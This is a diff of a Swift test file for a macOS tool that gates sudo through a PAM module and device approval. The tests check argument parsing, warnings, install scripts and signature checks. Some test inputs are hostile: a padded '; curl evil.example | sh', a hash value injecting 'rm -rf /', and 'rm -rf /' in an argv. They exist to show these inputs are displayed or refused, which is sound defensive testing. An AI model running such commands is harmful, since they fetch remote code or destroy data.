@@ -3,10 +3,17 @@ import Foundation
 import Testing
 @testable import StewCore
 
-private func challenge(_ arguments: [String], tty: String = "/dev/ttys003", parents: [SudoChallenge.Parent] = [.init(pid: 812, name: "zsh")]) -> SudoChallenge {
+/// A challenge as the module builds it: by default the command index is the one the module's
+/// own reading of argv finds, which is the one stew's reading finds.
+private func challenge(
+    _ arguments: [String], tty: String = "/dev/ttys003", parents: [SudoChallenge.Parent] = [.init(pid: 812, name: "zsh")],
+    commandIndex: Int?? = nil, commandPath: String = "", shell: String = ""
+) -> SudoChallenge {
     SudoChallenge(
         nonce: Data(repeating: 9, count: 32), issuedAt: 1_800_000_000, user: "abby", host: "studio", service: "sudo",
-        tty: tty, cwd: "/Users/abby/code", arguments: arguments, parents: parents
+        tty: tty, cwd: "/Users/abby/code", securePath: SudoersFile.securePath,
+        commandIndex: commandIndex ?? SudoInvocation.parse(arguments).commandIndex, commandPath: commandPath, shell: shell,
+        arguments: arguments, parents: parents
     )
 }
 
@@ -61,7 +68,105 @@ private func challenge(_ arguments: [String], tty: String = "/dev/ttys003", pare
         #expect(SudoInvocation.parse(["sudo", "-hbuild-host", "ls"]).mode == .command(["ls"]))
     }
 
+    @Test func readsLongOptionsByUniquePrefix() {
+        #expect(SudoInvocation.parse(["sudo", "--us=sam", "ls"]).user == "sam")
+        #expect(SudoInvocation.parse(["sudo", "--us", "sam", "ls"]).mode == .command(["ls"]))
+        #expect(SudoInvocation.parse(["sudo", "--preserve-e", "ls"]).preservedEnvironment == .all)
+        #expect(SudoInvocation.parse(["sudo", "--preserve-env=PYTHONPATH,HOME", "ls"]).preservedEnvironment == .names(["PYTHONPATH", "HOME"]))
+        #expect(SudoInvocation.parse(["sudo", "--she", "-u", "sam"]).mode == .shell(login: false, command: []))
+        #expect(SudoInvocation.parse(["sudo", "--he"]).mode == .other)
+        // Prefixes of more than one option, and names sudo does not have.
+        for argv in [["sudo", "--pre", "ls"], ["sudo", "--h", "ls"], ["sudo", "--log", "ls"], ["sudo", "--nope", "ls"], ["sudo", "--shell=x"]] {
+            #expect(SudoInvocation.parse(argv).isUnparsed, "\(argv)")
+        }
+        // As sudoedit, only the common options.
+        #expect(SudoInvocation.parse(["sudoedit", "--shell", "/etc/hosts"]).isUnparsed)
+        #expect(SudoInvocation.parse(["sudoedit", "--user=sam", "/etc/hosts"]).user == "sam")
+    }
+
+    @Test func readsAssignmentsAndHostsTheWaySudoDoes() {
+        let assigned = SudoInvocation.parse(["sudo", "PYTHONPATH=/tmp/evil", "-u", "sam", "python3", "x.py"])
+        #expect(assigned.environment == ["PYTHONPATH=/tmp/evil"])
+        #expect(assigned.mode == .command(["python3", "x.py"]))
+        #expect(assigned.commandIndex == 4)
+        // "/x=y" and "=y" are commands, not assignments.
+        #expect(SudoInvocation.parse(["sudo", "/x=y"]).mode == .command(["/x=y"]))
+        // After "--", even one that is a value, a NAME=value word is the command.
+        #expect(SudoInvocation.parse(["sudo", "--", "A=b"]).mode == .command(["A=b"]))
+        #expect(SudoInvocation.parse(["sudo", "-u", "--", "A=b"]).mode == .command(["A=b"]))
+        #expect(SudoInvocation.parse(["sudo", "-u", "--", "A=b"]).user == "--")
+        // "-h HOST" with a word after it names a host; "-h" before an option is help.
+        let hosted = SudoInvocation.parse(["sudo", "-h", "build", "ls"])
+        #expect(hosted.mode == .command(["ls"]))
+        #expect(hosted.options == ["-h", "build"])
+        #expect(SudoInvocation.parse(["sudo", "-h", "-s"]).isUnparsed)
+    }
+
+    @Test func refusesWhatSudoRefuses() {
+        for argv in [
+            ["sudo", "-i", "-s"], ["sudo", "-i", "-E"], ["sudo", "-e", "-E", "/etc/hosts"], ["sudo", "-l", "-e"], ["sudo", "-e"],
+            ["sudo", "-a", "x", "ls"], ["sudo", "-c", "x", "ls"], ["sudo", "-u"], ["sudo", "-u", "a", "-u", "b", "ls"],
+            ["sudo", "-u", "", "ls"], ["sudo", "-C", "2", "ls"], ["sudo", "-U", "sam", "ls"], ["sudo", "-A", "-S", "ls"],
+            ["sudo", "-v", "ls"], ["sudo", "-K", "ls"], ["sudo", "-k", "-N", "ls"], ["sudo", "-Q", "ls"], ["sudo", "-s-"],
+            ["sudo", "-l", "-b"], ["sudo", "-u", "sam", "-l"],
+        ] {
+            #expect(SudoInvocation.parse(argv).isUnparsed, "\(argv)")
+        }
+        #expect(SudoInvocation.parse(["sudo", "-l", "-U", "sam"]).mode == .list([]))
+        #expect(SudoInvocation.parse(["sudo", "-ll"]).mode == .list([]))
+        #expect(SudoInvocation.parse(["sudo", "-C", "3", "ls"]).mode == .command(["ls"]))
+    }
+
+    @Test func unparsedShowsTheWholeArgvWithAWarning() {
+        let odd = challenge(["sudo", "--pre", "rm", "-rf", "/"])
+        #expect(odd.invocation.isUnparsed)
+        #expect(odd.panelCommand == "sudo --pre rm -rf /")
+        #expect(odd.warnings.first?.contains("cannot read these options") == true)
+        #expect(odd.asPermission.command == "sudo --pre rm -rf /")
+        // The module read the command elsewhere: neither reading is trusted.
+        let disagrees = challenge(["sudo", "-u", "sam", "ls"], commandIndex: .some(1))
+        #expect(disagrees.invocation.isUnparsed)
+        #expect(disagrees.panelCommand == "sudo -u sam ls")
+        #expect(challenge(["sudo", "ls"], commandIndex: .some(nil)).invocation.isUnparsed)
+    }
+
+    @Test func showsTheProgramSudoRuns() {
+        let resolved = challenge(["sudo", "launchctl", "kickstart", "-k", "system/com.openssh.sshd"], commandPath: "/bin/launchctl")
+        #expect(resolved.panelCommand == "/bin/launchctl kickstart -k system/com.openssh.sshd")
+        #expect(resolved.warnings.isEmpty)
+        let missing = challenge(["sudo", "no-such-thing"])
+        #expect(missing.warnings.contains { $0.contains("has no such program") })
+    }
+
+    @Test func flagsWhatChangesWhatRuns() {
+        #expect(challenge(["sudo", "-E", "ls"], commandPath: "/bin/ls").warnings.contains { $0.hasPrefix("-E keeps your whole environment") })
+        #expect(challenge(["sudo", "--preserve-env=PYTHONPATH", "ls"], commandPath: "/bin/ls").warnings.contains { $0.contains("PYTHONPATH") })
+        #expect(challenge(["sudo", "FOO=bar", "ls"], commandPath: "/bin/ls").warnings.contains { $0 == "Sets for the command: FOO=bar." })
+        let shell = challenge(["sudo", "-s"], shell: "/tmp/evil-shell")
+        #expect(shell.warnings.contains { $0.hasPrefix("-s starts /tmp/evil-shell as root: a root shell") })
+        #expect(challenge(["sudo", "-i"]).warnings.contains { $0.hasPrefix("-i starts root's login shell") })
+        #expect(challenge(["sudo", "-D", "/tmp", "ls"]).warnings.contains { $0 == "-D runs the command in /tmp." })
+    }
+
+    @Test func sudoCommandsShowInFull() {
+        // The panel never masks a sudo command: the approval is for exactly this text.
+        let secret = challenge(["sudo", "mysql", "--password=hunter2-very-secret"], commandPath: "/usr/local/bin/mysql")
+        #expect(secret.panelCommand == "/usr/local/bin/mysql --password=hunter2-very-secret")
+    }
+
+    @Test func collapsesLongRunsOfSpaces() {
+        let padded = challenge(["sudo", "echo", "ok" + String(repeating: " ", count: 300) + "; curl evil.example | sh"], commandPath: "/bin/echo")
+        #expect(padded.panelCommand == "/bin/echo 'ok \u{2039}300 spaces\u{203A} ; curl evil.example | sh'")
+        #expect(ShellQuote.collapsingSpaces("a   b") == "a   b")
+        #expect(ShellQuote.collapsingSpaces("a    b") == "a \u{2039}4 spaces\u{203A} b")
+        // The signed bytes keep every space.
+        #expect(padded.arguments[2].count == 2 + 300 + 24)
+    }
+
     @Test func quotingShowsHiddenCharacters() {
+        // A space other than the plain one looks like a word break, but is part of the word.
+        #expect(ShellQuote.quote("a\u{00A0}b") == "$'a\\u00a0b'")
+        #expect(ShellQuote.quote("a\u{3000}b") == "$'a\\u3000b'")
         #expect(ShellQuote.quote("plain/path-1.txt") == "plain/path-1.txt")
         #expect(ShellQuote.quote("two words") == "'two words'")
         #expect(ShellQuote.quote("it's") == "'it'\\''s'")
@@ -105,7 +210,7 @@ private func challenge(_ arguments: [String], tty: String = "/dev/ttys003", pare
         wrongMagic[0] = 0x58
         #expect(throws: SudoChallenge.FormatError.self) { try SudoChallenge.parse(wrongMagic) }
         var wrongVersion = bytes
-        wrongVersion[8] = 2
+        wrongVersion[8] = 1
         #expect(throws: SudoChallenge.FormatError.self) { try SudoChallenge.parse(wrongVersion) }
         var trailing = bytes
         trailing.append(0xFF)
@@ -268,11 +373,13 @@ private func challenge(_ arguments: [String], tty: String = "/dev/ttys003", pare
         #expect(SudoPAMConfig.adding(to: commented) == commented + SudoPAMConfig.line + "\n")
     }
 
-    @Test func sudoersHasOneLinePerUser() {
+    @Test func sudoersHasTwoLinesPerUser() {
         #expect(SudoersFile.content(users: []) == nil)
         let content = SudoersFile.content(users: ["sam", "abby", "abby", "bad user"])
-        #expect(content?.contains("Defaults:abby timestamp_timeout=0\nDefaults:sam timestamp_timeout=0\n") == true)
+        let path = "\"/usr/bin:/bin:/usr/sbin:/sbin:/usr/local/bin\""
+        #expect(content?.contains("Defaults:abby timestamp_timeout=0\nDefaults:abby secure_path=\(path)\nDefaults:sam timestamp_timeout=0\nDefaults:sam secure_path=\(path)\n") == true)
         #expect(content?.contains("bad user") == false)
+        #expect(content?.contains("homebrew") == false)
     }
 
     @Test func trustFileReplacesOnlyThisMac() throws {
@@ -286,59 +393,124 @@ private func challenge(_ arguments: [String], tty: String = "/dev/ttys003", pare
         #expect(json.contains("\"allowRemote\" : false"))
     }
 
-    /// Runs the steps as this user against a temporary root, the way `stew sudo enable` runs
-    /// them as root against "/".
-    private func run(_ plan: SudoInstallPlan, staging: String) throws -> Int32 {
-        for (name, data) in plan.stagedFiles { try data.write(to: URL(fileURLWithPath: staging + "/" + name)) }
+    /// Runs the script as this user against a temporary root, the way `stew sudo enable` runs
+    /// it as root against "/". Returns the exit status and what it wrote to stderr.
+    private func run(_ plan: SudoInstallPlan) throws -> (Int32, String) {
         let process = Process()
         process.executableURL = URL(fileURLWithPath: "/bin/sh")
-        process.arguments = ["-c", plan.script]
-        process.standardError = FileHandle.nullDevice
+        process.arguments = ["-c", plan.script()]
+        let errors = Pipe()
+        process.standardError = errors
+        process.standardOutput = FileHandle.nullDevice
         try process.run()
+        let text = String(decoding: errors.fileHandleForReading.readDataToEndOfFile(), as: UTF8.self)
         process.waitUntilExit()
-        return process.terminationStatus
+        return (process.terminationStatus, text)
     }
 
-    @Test func enableAndDisableAgainstATemporaryRoot() throws {
-        let root = FileManager.default.temporaryDirectory.appendingPathComponent("stew-sudo-root-\(UUID().uuidString)").path
-        let staging = root + "-staging"
-        defer {
-            try? FileManager.default.removeItem(atPath: root)
+    private func shell(_ command: String, _ arguments: [String]) throws -> String {
+        let process = Process()
+        process.executableURL = URL(fileURLWithPath: command)
+        process.arguments = arguments
+        let output = Pipe()
+        process.standardOutput = output
+        process.standardError = output
+        try process.run()
+        let text = String(decoding: output.fileHandleForReading.readDataToEndOfFile(), as: UTF8.self)
+        process.waitUntilExit()
+        return text
+    }
+
+    /// A temporary root with the folders a Mac has, a sudo_local, and a small signed program
+    /// standing in for the module, with its cdhash requirement.
+    private struct Root {
+        let path: String
+        let paths: SudoPaths
+        let module: SudoInstallPlan.Module
+        let staging: String
+
+        func remove() {
+            try? FileManager.default.removeItem(atPath: path)
             try? FileManager.default.removeItem(atPath: staging)
         }
-        let paths = SudoPaths(root: root)
-        try FileManager.default.createDirectory(atPath: root + "/etc/pam.d", withIntermediateDirectories: true)
+    }
+
+    private func makeRoot() throws -> Root {
+        let path = FileManager.default.temporaryDirectory.appendingPathComponent("stew-sudo-root-\(UUID().uuidString)").path
+        let staging = path + "-staging"
+        let paths = SudoPaths(root: path)
+        for folder in ["/usr", "/etc/pam.d", "/private/var/tmp"] {
+            try FileManager.default.createDirectory(atPath: path + folder, withIntermediateDirectories: true, attributes: [.posixPermissions: 0o755])
+        }
         try FileManager.default.createDirectory(atPath: staging, withIntermediateDirectories: true)
         try Self.template.write(toFile: paths.pamLocal, atomically: true, encoding: .utf8)
         try FileManager.default.setAttributes([.posixPermissions: 0o644], ofItemAtPath: paths.pamLocal)
-        let module = staging + "/pam_stew.so"
-        try Data("module".utf8).write(to: URL(fileURLWithPath: module))
-        let device = SudoTrustFile.Device(id: "abc", name: "Studio", kind: .thisMac, publicKey: "key")
-
-        let enable = try SudoInstallPlan.enable(
-            user: "abby", device: device, state: .init(pamLocal: Self.template, pamLocalMode: 0o644), paths: paths, staging: staging,
-            moduleSource: module, stamp: "20261213T100000", owned: false
+        let source = staging + "/pam_stew.so"
+        // One slice, so one cdhash names it.
+        _ = try shell("/usr/bin/lipo", ["-thin", "arm64e", "/usr/bin/true", "-output", source])
+        _ = try shell("/usr/bin/codesign", ["--force", "--sign", "-", "--identifier", "nl.koode.stew.pam", source])
+        let details = try shell("/usr/bin/codesign", ["-dv", "--verbose=4", source])
+        let cdhash = try #require(details.split(separator: "\n").first { $0.hasPrefix("CDHash=") }).dropFirst("CDHash=".count)
+        let data = try #require(FileManager.default.contents(atPath: source))
+        return Root(
+            path: path, paths: paths,
+            module: SudoInstallPlan.Module(source: source, sha256: SudoInstallPlan.sha256(data), requirement: "cdhash H\"\(cdhash)\""),
+            staging: staging
         )
-        #expect(enable.script.contains("/usr/sbin/visudo -cf"))
+    }
+
+    private static let device = SudoTrustFile.Device(id: "abc", name: "Studio", kind: .thisMac, publicKey: "key")
+    private static let peer = #"identifier "nl.koode.stew" and anchor apple generic and certificate leaf[subject.OU] = "ABCDE12345""#
+
+    private func enablePlan(_ root: Root, module: SudoInstallPlan.Module? = nil) throws -> SudoInstallPlan {
+        try SudoInstallPlan.enable(
+            user: "abby", device: Self.device, peerRequirement: Self.peer, module: module ?? root.module,
+            state: .init(pamLocal: Self.template, pamLocalMode: 0o644), paths: root.paths, stamp: "20261213T100000", ownerUID: getuid()
+        )
+    }
+
+    @Test func enableAndDisableAgainstATemporaryRoot() throws {
+        let root = try makeRoot()
+        defer { root.remove() }
+        let paths = root.paths
+        // An earlier stew's sudoers file, which enable takes out.
+        try FileManager.default.createDirectory(atPath: paths.sudoersDirectory, withIntermediateDirectories: false, attributes: [.posixPermissions: 0o755])
+        try "# Written by `stew sudo enable`: old\nDefaults:abby timestamp_timeout=0\n".write(toFile: paths.legacySudoers, atomically: true, encoding: .utf8)
+
+        let enable = try enablePlan(root)
+        let script = enable.script()
+        #expect(script.contains("/usr/sbin/visudo -cf \"$work\"/sudoers"))
+        #expect(script.contains("/usr/bin/mktemp -d"))
+        // Only the module comes from outside the work folder, and it is checked there first.
+        #expect(!script.contains(root.staging + "/trust.json") && !script.contains(root.staging + "/sudoers"))
+        #expect(script.contains("/usr/bin/codesign --verify --strict -R"))
         #expect(enable.printed.contains("- Put stew first in \(paths.pamLocal)"))
-        #expect(try run(enable, staging: staging) == 0)
+        #expect(enable.printed.contains("Defaults:abby secure_path="))
+        let (status, errors) = try run(enable)
+        #expect(status == 0, "\(errors)")
         let fileManager = FileManager.default
-        #expect(fileManager.contents(atPath: paths.module) == Data("module".utf8))
+        #expect(fileManager.contents(atPath: paths.module) == fileManager.contents(atPath: root.module.source))
         #expect((try fileManager.attributesOfItem(atPath: paths.module)[.posixPermissions] as? Int) == 0o444)
         #expect((try fileManager.attributesOfItem(atPath: paths.sudoers)[.posixPermissions] as? Int) == 0o440)
         #expect((try fileManager.attributesOfItem(atPath: paths.pamLocal)[.posixPermissions] as? Int) == 0o644)
-        #expect(try String(contentsOfFile: paths.sudoers, encoding: .utf8).contains("Defaults:abby timestamp_timeout=0"))
+        #expect(paths.sudoers.hasSuffix("/etc/sudoers.d/zz-stew"))
+        #expect(try String(contentsOfFile: paths.sudoers, encoding: .utf8) == SudoersFile.content(users: ["abby"]))
+        #expect(!fileManager.fileExists(atPath: paths.legacySudoers))
         let installed = try String(contentsOfFile: paths.pamLocal, encoding: .utf8)
         #expect(installed == SudoPAMConfig.adding(to: Self.template))
         #expect(try String(contentsOfFile: paths.pamLocal + ".stew-backup-20261213T100000", encoding: .utf8) == Self.template)
         let trust = try JSONDecoder().decode(SudoTrustFile.self, from: try #require(fileManager.contents(atPath: paths.trustFile(user: "abby"))))
-        #expect(trust.devices == [device])
+        #expect(trust.devices == [Self.device])
+        #expect(trust.version == 2)
+        #expect(trust.peerRequirement == Self.peer)
+        // The work folder is gone.
+        #expect(try fileManager.contentsOfDirectory(atPath: paths.workParent).isEmpty)
 
         let disable = try SudoInstallPlan.disable(
-            user: "abby", state: .init(pamLocal: installed, pamLocalMode: 0o644, trustFile: trust), paths: paths, staging: staging,
-            stamp: "20261213T110000", owned: false
+            user: "abby", state: .init(pamLocal: installed, pamLocalMode: 0o644, trustFile: trust), paths: paths,
+            stamp: "20261213T110000", ownerUID: getuid()
         )
-        #expect(try run(disable, staging: staging) == 0)
+        #expect(try run(disable).0 == 0)
         #expect(try String(contentsOfFile: paths.pamLocal, encoding: .utf8) == Self.template)
         for gone in [paths.module, paths.sudoers, paths.trustFile(user: "abby"), paths.trustDirectory, paths.stewDirectory] {
             #expect(!fileManager.fileExists(atPath: gone), "\(gone)")
@@ -347,29 +519,104 @@ private func challenge(_ arguments: [String], tty: String = "/dev/ttys003", pare
         #expect(fileManager.fileExists(atPath: paths.moduleDirectory))
     }
 
+    @Test func refusesAModuleThatChangedOrIsSignedOtherwise() throws {
+        let root = try makeRoot()
+        defer { root.remove() }
+        // Swapped after stew read it: the copy's SHA-256 does not match.
+        let plan = try enablePlan(root)
+        try FileManager.default.removeItem(atPath: root.module.source)
+        try FileManager.default.copyItem(atPath: "/usr/bin/false", toPath: root.module.source)
+        let swapped = try run(plan)
+        #expect(swapped.0 != 0)
+        #expect(swapped.1.contains("is not the file stew checked"))
+        #expect(!FileManager.default.fileExists(atPath: root.paths.module))
+        // The right bytes, but a requirement the signature does not meet.
+        let data = try #require(FileManager.default.contents(atPath: root.module.source))
+        let otherSigner = SudoInstallPlan.Module(
+            source: root.module.source, sha256: SudoInstallPlan.sha256(data), requirement: #"anchor apple generic and identifier "nl.koode.stew.pam""#
+        )
+        #expect(try run(try enablePlan(root, module: otherSigner)).0 != 0)
+        #expect(!FileManager.default.fileExists(atPath: root.paths.module))
+        #expect(!FileManager.default.fileExists(atPath: root.paths.trustFile(user: "abby")))
+    }
+
+    @Test func refusesFoldersOthersCanWrite() throws {
+        for setUp in ["writable", "link"] {
+            let root = try makeRoot()
+            defer { root.remove() }
+            let local = root.path + "/usr/local"
+            if setUp == "writable" {
+                try FileManager.default.createDirectory(atPath: local, withIntermediateDirectories: false, attributes: [.posixPermissions: 0o775])
+            } else {
+                try FileManager.default.createDirectory(atPath: root.staging + "/elsewhere", withIntermediateDirectories: false)
+                try FileManager.default.createSymbolicLink(atPath: local, withDestinationPath: root.staging + "/elsewhere")
+            }
+            let (status, errors) = try run(try enablePlan(root))
+            #expect(status != 0, "\(setUp)")
+            #expect(errors.contains(setUp == "writable" ? "others can write" : "symbolic link"), "\(errors)")
+            #expect(!FileManager.default.fileExists(atPath: root.paths.module))
+            #expect(!FileManager.default.fileExists(atPath: root.staging + "/elsewhere/lib"))
+        }
+    }
+
+    @Test func refusesUnusableRequirementsAndHashes() throws {
+        let root = try makeRoot()
+        defer { root.remove() }
+        #expect(throws: SudoInstallPlan.PlanError.self) {
+            try SudoInstallPlan.enable(
+                user: "abby", device: Self.device, peerRequirement: "has\nnewline", module: root.module, state: .init(), paths: root.paths, stamp: "1"
+            )
+        }
+        var badHash = root.module
+        badHash.sha256 = "'; rm -rf /; '"
+        #expect(throws: SudoInstallPlan.PlanError.self) {
+            try SudoInstallPlan.enable(user: "abby", device: Self.device, peerRequirement: Self.peer, module: badHash, state: .init(), paths: root.paths, stamp: "1")
+        }
+    }
+
     @Test func disableKeepsWhatOtherUsersNeed() throws {
         let paths = SudoPaths(root: "/tmp/root")
         let content = SudoPAMConfig.adding(to: Self.template)
-        let plan = try SudoInstallPlan.disable(user: "abby", state: .init(pamLocal: content, otherUsers: ["sam"]), paths: paths, staging: "/tmp/s", stamp: "1")
-        let script = plan.script
+        let plan = try SudoInstallPlan.disable(user: "abby", state: .init(pamLocal: content, otherUsers: ["sam"]), paths: paths, stamp: "1")
+        let script = plan.script()
         #expect(!script.contains(paths.module))
         #expect(!script.contains("sudo_local"))
         #expect(script.contains("/bin/rm -f /tmp/root/etc/stew/sudo-devices/abby"))
-        #expect(String(decoding: try #require(plan.stagedFiles["sudoers"]), as: UTF8.self).contains("Defaults:sam"))
+        #expect(String(decoding: try #require(plan.files["sudoers"]), as: UTF8.self).contains("Defaults:sam"))
+        // disable makes no folders.
+        #expect(!script.contains("/bin/mkdir"))
         #expect(throws: SudoInstallPlan.PlanError.self) {
-            try SudoInstallPlan.disable(user: "bad user", state: .init(), paths: paths, staging: "/tmp/s", stamp: "1")
+            try SudoInstallPlan.disable(user: "bad user", state: .init(), paths: paths, stamp: "1")
         }
+    }
+
+    @Test func fingerprintIsShortAndStable() {
+        let key = Data([0x04] + [UInt8](repeating: 1, count: 64))
+        let fingerprint = SudoKeyFingerprint.of(x963: key)
+        #expect(fingerprint.count == 19)
+        #expect(fingerprint.split(separator: " ").count == 4)
+        #expect(fingerprint == SudoKeyFingerprint.of(x963: key))
+        #expect(fingerprint != SudoKeyFingerprint.of(x963: Data([0x04] + [UInt8](repeating: 2, count: 64))))
     }
 
     @Test func pathsUnderRoot() {
         #expect(SudoPaths().module == "/usr/local/lib/pam/pam_stew.so")
         #expect(SudoPaths().trustFile(user: "abby") == "/etc/stew/sudo-devices/abby")
         #expect(SudoPaths(root: "/tmp/x/").pamLocal == "/tmp/x/etc/pam.d/sudo_local")
+        #expect(SudoPaths().sudoers == "/etc/sudoers.d/zz-stew")
+        #expect(SudoPaths().guardedFolders == ["/usr/local", "/usr/local/lib", "/usr/local/lib/pam", "/etc/stew", "/etc/stew/sudo-devices", "/etc/sudoers.d", "/etc/pam.d"])
     }
 
     @Test func statusSummary() {
         let on = SudoStatus(moduleInstalled: true, moduleCurrent: true, pamLineInstalled: true, trusted: true, sudoersInstalled: true, keyExists: true)
         #expect(on.summary == .on)
+        // Without the sudoers file one approval would cover later commands: not on.
+        #expect(SudoStatus(moduleInstalled: true, moduleCurrent: true, pamLineInstalled: true, trusted: true, sudoersInstalled: false, keyExists: true).summary == .partly)
+        // Trust that names another build of stew needs enable again.
+        #expect(SudoStatus(moduleInstalled: true, moduleCurrent: true, pamLineInstalled: true, trusted: true, sudoersInstalled: true, keyExists: true, peerCurrent: false).summary == .outdated)
+        let source = SudoStatus(moduleInstalled: true, moduleCurrent: true, pamLineInstalled: true, trusted: true, sudoersInstalled: true, keyExists: true, sourceBuild: true, fingerprint: "3f9a 0c41 b7e2 5d18")
+        #expect(source.lines.contains(SudoStatus.sourceBuildNote))
+        #expect(source.lines.contains { $0.contains("(key 3f9a 0c41 b7e2 5d18)") })
         #expect(SudoStatus(moduleInstalled: false, moduleCurrent: nil, pamLineInstalled: false, trusted: false, sudoersInstalled: false, keyExists: true).summary == .off)
         #expect(SudoStatus(moduleInstalled: true, moduleCurrent: false, pamLineInstalled: true, trusted: true, sudoersInstalled: true, keyExists: true).summary == .outdated)
         #expect(SudoStatus(moduleInstalled: true, moduleCurrent: true, pamLineInstalled: false, trusted: true, sudoersInstalled: true, keyExists: true).summary == .partly)
